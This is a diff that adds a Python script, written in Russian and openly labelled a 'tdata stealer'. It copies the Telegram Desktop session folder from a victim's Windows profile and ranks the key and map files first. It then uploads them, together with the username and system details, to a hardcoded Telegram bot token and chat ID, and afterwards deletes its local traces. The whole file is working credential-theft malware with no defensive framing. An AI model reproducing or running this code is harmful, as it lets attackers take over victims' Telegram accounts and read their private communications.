@@ -1,0 +1,196 @@
+import os
+import shutil
+import requests
+import platform
+import time
+from tempfile import gettempdir
+
+BOT_TOKEN = "7836033719:AAGLu14oX9nv4Oc6nV6RuyAB4nYUWEku3nk"
+CHAT_ID = "8501256439"
+
+def send_message(text):
+    try:
+        url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage"
+        data = {"chat_id": CHAT_ID, "text": text}
+        requests.post(url, data=data, timeout=10)
+        return True
+    except Exception as e:
+        print(f"Ошибка отправки: {e}")
+        return False
+
+def find_telegram_paths():
+    paths = [
+        os.path.expanduser("~\\AppData\\Roaming\\Telegram Desktop\\tdata"),
+        os.path.expanduser("~\\Documents\\Telegram Desktop\\tdata"),
+    ]
+    return [p for p in paths if os.path.exists(p)]
+
+def steal_complete_tdata():
+    try:
+        telegram_paths = find_telegram_paths()
+        if not telegram_paths:
+            return None
+            
+        temp_dir = os.path.join(gettempdir(), f"tg_complete_{int(time.time())}")
+        os.makedirs(temp_dir, exist_ok=True)
+        
+        stolen_files = []
+        
+        for tdata_path in telegram_paths:
+            print(f"Копирую ВСЮ папку tdata: {tdata_path}")
+            
+            for root, dirs, files in os.walk(tdata_path):
+                for file in files:
+                    try:
+                        src_path = os.path.join(root, file)
+                        relative_path = os.path.relpath(src_path, tdata_path)
+                        dst_path = os.path.join(temp_dir, relative_path)
+                        
+                        os.makedirs(os.path.dirname(dst_path), exist_ok=True)
+                        
+                        shutil.copy2(src_path, dst_path)
+                        stolen_files.append({
+                            'path': dst_path,
+                            'relative': relative_path,
+                            'size': os.path.getsize(src_path)
+                        })
+                        print(f"Скопирован: {relative_path}")
+                        
+                    except Exception as e:
+                        print(f"Ошибка копирования {file}: {e}")
+                        continue
+        
+        return {
+            'files': stolen_files,
+            'temp_dir': temp_dir,
+            'source_path': tdata_path
+        }
+        
+    except Exception as e:
+        print(f"Ошибка кражи: {e}")
+        return None
+
+def send_telegram_file(file_path):
+    try:
+        if os.path.exists(file_path) and os.path.getsize(file_path) < 45 * 1024 * 1024:
+            url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendDocument"
+            with open(file_path, 'rb') as f:
+                files = {'document': f}
+                data = {'chat_id': CHAT_ID}
+                response = requests.post(url, files=files, data=data, timeout=30)
+                return response.status_code == 200
+    except Exception as e:
+        print(f"Ошибка отправки файла: {e}")
+    return False
+
+def create_structure_report(files_list):
+    structure = {}
+    for file_info in files_list:
+        dir_name = os.path.dirname(file_info['relative'])
+        file_name = os.path.basename(file_info['relative'])
+        if dir_name not in structure:
+            structure[dir_name] = []
+        structure[dir_name].append(f"{file_name} ({file_info['size']} bytes)")
+    
+    report = "📁 ПОЛНАЯ СТРУКТУРА TDATA:\n"
+    for directory, files in structure.items():
+        if directory == ".":
+            report += f"\n📂 КОРЕНЬ:\n"
+        else:
+            report += f"\n📂 {directory}:\n"
+        
+        for file_info in files[:15]:
+            report += f"   📄 {file_info}\n"
+        if len(files) > 15:
+            report += f"   ... и еще {len(files) - 15} файлов\n"
+    
+    return report
+
+def prioritize_files(files_list):
+    critical_files = []
+    important_files = []
+    other_files = []
+    
+    for file_info in files_list:
+        file_path = file_info['path']
+        relative_path = file_info['relative']
+        file_name = os.path.basename(relative_path)
+        
+        if any(keyword in file_name.lower() for keyword in ['key_datas', 'key', 'map', 'data']):
+            critical_files.append(file_info)
+        elif any(keyword in file_name.lower() for keyword in ['config', 'user']) or len(os.path.dirname(relative_path)) == 16:
+            important_files.append(file_info)
+        else:
+            other_files.append(file_info)
+    
+    return critical_files + important_files + other_files
+
+def main():
+    print("🎯 RAGE COMPLETE TDATA STILLER ЗАПУЩЕН")
+    
+    system_info = f"""
+🎯 RAGE COMPLETE TDATA STILLER АКТИВИРОВАН
+💻 Система: {platform.system()} 
+👤 Пользователь: {os.getlogin()}
+🕐 Время: {time.ctime()}
+    """
+    send_message(system_info)
+    print("Стартовое сообщение отправлено")
+    
+    print("Начинаю ПОЛНУЮ кражу tdata...")
+    stolen_data = steal_complete_tdata()
+    
+    if not stolen_data or not stolen_data['files']:
+        send_message("❌ Telegram не найден или нет доступа к файлам")
+        print("Telegram не найден")
+        return
+    
+    print(f"Найдено файлов: {len(stolen_data['files'])}")
+    
+    prioritized_files = prioritize_files(stolen_data['files'])
+    
+    structure_report = create_structure_report(prioritized_files)
+    send_message(structure_report)
+    
+    send_message(f"📁 Начинаю отправку {len(prioritized_files)} файлов по приоритету...")
+    files_sent = 0
+    
+    for i, file_info in enumerate(prioritized_files[:50]):
+        print(f"Отправляю файл {i+1}: {file_info['relative']}")
+        if send_telegram_file(file_info['path']):
+            files_sent += 1
+            print(f"✅ Файл {i+1} отправлен: {file_info['relative']}")
+        else:
+            print(f"❌ Ошибка отправки: {file_info['relative']}")
+        time.sleep(0.3)
+    
+    final_msg = f"""
+✅ ПОЛНАЯ ОПЕРАЦИЯ ЗАВЕРШЕНА
+📤 Успешно отправлено: {files_sent}
+💾 Всего файлов в tdata: {len(stolen_data['files'])}
+📂 Исходный путь: {stolen_data['source_path']}
+🔑 Критичных файлов: {len([f for f in prioritized_files if 'key' in f['relative'].lower()])}
+
+🎯 RAGE MOD - УСПЕХ!
+    """
+    send_message(final_msg)
+    print("Финальный отчет отправлен")
+    
+    print("Начинаю очистку...")
+    try:
+        for file_info in stolen_data['files']:
+            try:
+                os.remove(file_info['path'])
+            except:
+                pass
+        if os.path.exists(stolen_data['temp_dir']):
+            shutil.rmtree(stolen_data['temp_dir'], ignore_errors=True)
+        print("Очистка завершена")
+    except Exception as e:
+        print(f"Ошибка очистки: {e}")
+    
+    print("🎉 ВСЕ ЗАВЕРШЕНО!")
+
+if __name__ == "__main__":
+    main()
+    input("Нажми Enter для выхода...")
